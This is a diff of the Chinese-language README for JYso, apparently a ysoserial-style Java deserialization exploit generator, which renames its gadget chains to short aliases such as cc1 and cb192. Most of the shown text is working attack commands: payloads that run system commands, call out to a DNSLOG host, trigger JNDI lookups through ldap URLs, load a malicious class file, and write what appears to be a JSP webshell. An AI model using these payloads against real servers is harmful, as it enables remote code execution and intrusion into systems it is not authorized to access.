@@ -22,11 +22,11 @@
        C3P0WrapperConnPool
        Click1                                      @artsploit                             click-nodeps:2.3.0, javax.servlet-api:3.1.0
        Clojure                                     @JackOfMostTrades                      clojure:1.8.0
-       CommonsBeanutils160                                                                commons-beanutils:1.6.0
-       CommonsBeanutils192                         @frohoff                               commons-beanutils:1.9.2, commons-collections:3.1, commons-logging:1.2
-       CommonsBeanutils1183                                                               commons-beanutils:1.8.3, commons-beanutils:1.7X
-       CommonsBeanutils2183                                                               commons-beanutils:1.8.3, commons-beanutils:1.7X
-       CommonsBeanutils3183                                                               commons-beanutils:1.8.3, commons-beanutils:1.7X
+       cb160                                                                commons-beanutils:1.6.0
+       cb192                         @frohoff                               commons-beanutils:1.9.2, commons-collections:3.1, commons-logging:1.2
+       cb1183                                                               commons-beanutils:1.8.3, commons-beanutils:1.7X
+       cb2183                                                               commons-beanutils:1.8.3, commons-beanutils:1.7X
+       cb3183                                                               commons-beanutils:1.8.3, commons-beanutils:1.7X
        CommonsBeanutilsAttrCompare183              @SummerSec                             commons-beanutils:1.8.3, commons-beanutils:1.7X
        CommonsBeanutilsAttrCompare192              @水滴                                    commons-beanutils:1.9.2
        CommonsBeanutilsJDBC                        @QI4L                                  commons-beanutils:1.9.2
@@ -35,23 +35,23 @@
        CommonsBeanutilsObjectToStringComparator192 @水滴                                    commons-beanutils:1.9.2, commons-lang3:3.10
        CommonsBeanutilsPropertySource183           @SummerSec                             commons-beanutils:1.8.3, commons-beanutils:1.7X
        CommonsBeanutilsPropertySource192           @SummerSec                             commons-beanutils:1.9.2
-       CommonsCollections1                         @frohoff                               commons-collections:3.1
-       CommonsCollections2                         @frohoff                               commons-collections4:4.0
-       CommonsCollections3                         @frohoff                               commons-collections:3.1
-       CommonsCollections4                         @frohoff                               commons-collections4:4.0
-       CommonsCollections5                         @matthias_kaiser, @jasinner            commons-collections:3.1
-       CommonsCollections6                         @matthias_kaiser                       commons-collections:3.1
-       CommonsCollections7                         @scristalli, @hanyrax, @EdoardoVignati commons-collections:3.1
-       CommonsCollections8                         @navalorenzo                           commons-collections4:4.0
-       CommonsCollections9                         @梅子酒                                 commons-collections:3.2.1
-       CommonsCollections10                                                               commons-collections:3.2.1
-       CommonsCollections11
-       CommonsCollections12                        @Jayl1n                                commons-collections:3.2.1
-       CommonsCollections13                        @Unam4                                 commons-collections:3.1
-       CommonsCollectionsK1                                                               commons-collections:3.1
-       CommonsCollectionsK2                                                               commons-collections:4.0
-       CommonsCollectionsK3                        @matthias_kaiser                       commons-collections:3.1
-       CommonsCollectionsK4                        @matthias_kaiser                       commons-collections:4.0
+       cc1                         @frohoff                               commons-collections:3.1
+       cc2                         @frohoff                               commons-collections4:4.0
+       cc3                         @frohoff                               commons-collections:3.1
+       cc4                         @frohoff                               commons-collections4:4.0
+       cc5                         @matthias_kaiser, @jasinner            commons-collections:3.1
+       cc6                         @matthias_kaiser                       commons-collections:3.1
+       cc7                         @scristalli, @hanyrax, @EdoardoVignati commons-collections:3.1
+       cc8                         @navalorenzo                           commons-collections4:4.0
+       cc9                         @梅子酒                                 commons-collections:3.2.1
+       cc10                                                               commons-collections:3.2.1
+       cc11
+       cc12                        @Jayl1n                                commons-collections:3.2.1
+       cc13                        @Unam4                                 commons-collections:3.1
+       ccK1                                                               commons-collections:3.1
+       ccK2                                                               commons-collections:4.0
+       ccK3                        @matthias_kaiser                       commons-collections:3.1
+       ccK4                        @matthias_kaiser                       commons-collections:4.0
        Fastjson1
        Fastjson2
        FileUpload1
@@ -173,43 +173,43 @@ java -jar JYso-[version].jar -y -g [payload] -p '[command]' -i -f evil.ser
 **JNDI中同理**
 
 ```java
-ldap://127.0.0.1:1389/Deserialization/CommonsCollections1/command/Base64/[base64_encoded_DL-xxx.org])
+ldap://127.0.0.1:1389/Deserialization/cc1/command/Base64/[base64_encoded_DL-xxx.org])
 ```
 
 **命令执行示例**:
 
 ```shell
-java -jar JYso-[version].jar -y -g CommonsCollections1 -p PB-lin-b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==
+java -jar JYso-[version].jar -y -g cc1 -p PB-lin-b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==
 ```
 
 **DNSLOG示例**：
 
 ```shell
-java -jar JYso-[version].jar -y -g CommonsCollections1 -p 'DL-xxx.org'
+java -jar JYso-[version].jar -y -g cc1 -p 'DL-xxx.org'
 ```
 
 **脚本引擎解析 JS 代码示例**：
 
 ```shell
-java -jar JYso-[version].jar -y -g CommonsCollections1 -p 'SE-b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA=='
+java -jar JYso-[version].jar -y -g cc1 -p 'SE-b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA=='
 ```
 
 **文件写入示例**：
 
 ```shell
-java -jar JYso-[version].jar -y -g CommonsCollections1 -p 'WF-L3RtcC8xLmpzcA==#PCVAcGFnZSBwYWdlR.....'
+java -jar JYso-[version].jar -y -g cc1 -p 'WF-L3RtcC8xLmpzcA==#PCVAcGFnZSBwYWdlR.....'
 ```
 
 **触发 JNDI 查询注入示例**：
 
 ```shell
-java -jar JYso-[version].jar -y -g CommonsCollections1 -p 'JD-ldap://127.0.0.1:1389/Basic/Command/Base64/b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA=='
+java -jar JYso-[version].jar -y -g cc1 -p 'JD-ldap://127.0.0.1:1389/Basic/Command/Base64/b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA=='
 ```
 
 **普通命令执行示例**：
 
 ```shell
-java -jar JYso-[version].jar -y -g CommonsCollections1 -p 'open -a Calculator.app'
+java -jar JYso-[version].jar -y -g cc1 -p 'open -a Calculator.app'
 ```
 
 > 更多使用可以看链子对应代码处的具体注释。
@@ -224,7 +224,7 @@ java -jar JYso-[version].jar -y -g CommonsCollections1 -p 'open -a Calculator.ap
 示例：
 
 ```shell
-java -jar JYso-[version].jar -y -g CommonsCollections3 -p LF-/tmp/evil.class -f cc3.ser
+java -jar JYso-[version].jar -y -g cc3 -p LF-/tmp/evil.class -f cc3.ser
 ```
 
 对于 `TemplatesImpl` 使用该功能不会直接打印在回显上，需要-f来保存在使用
@@ -303,7 +303,7 @@ java -jar JYso-[version].jar -y -g CommonsCollections3 -p LF-/tmp/evil.class -f 
 
 - all：探测全部的类；
 - common：探测不常在黑名单中的 CommonsBeanutils2/C3P0/AspectJWeaver/bsh/winlinux；
-- 指定类：使用对应链中的关键字 CommonsCollections24:xxxx.dns.log 。
+- 指定类：使用对应链中的关键字 cc4:xxxx.dns.log 。
 
 示例：`all:xxx.dns.log`
 
@@ -348,16 +348,16 @@ ldap://127.0.0.1:1389/Deserialization/URLDNS/command/Base64/[base64_encoded_all:
 * `cc`,`cc4`,`cb`,`hibernate`,`rome`,`rhino`,`spring`
 
 * 利用方式：
-* SignedObjectPayload -> 'CC:CommonsCollections6:b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==:1:10000' 最后两个参数是反序列化的类型
+* SignedObjectPayload -> 'CC:cc6:b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==:1:10000' 最后两个参数是反序列化的类型
 
 + JNDI-Injection-Exploit 用法：
 ```
-ldap://127.0.0.1:1389/Deserialization/SignedObject/command/Base64/CC:commonscollections6:[base64_encoded_cmd]:1::10000)
+ldap://127.0.0.1:1389/Deserialization/SignedObject/command/Base64/CC:cc6:[base64_encoded_cmd]:1::10000)
 ```
 
 + ysoserial
 ```
-java -jar JYso-[version].jar -y -g [Gadget] -p "CC:CommonsCollections6:b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==:1:10000" 
+java -jar JYso-[version].jar -y -g [Gadget] -p "CC:cc6:b3BlbiAtYSBDYWxjdWxhdG9yLmFwcA==:1:10000" 
 ```
 
 # 普通命令执行
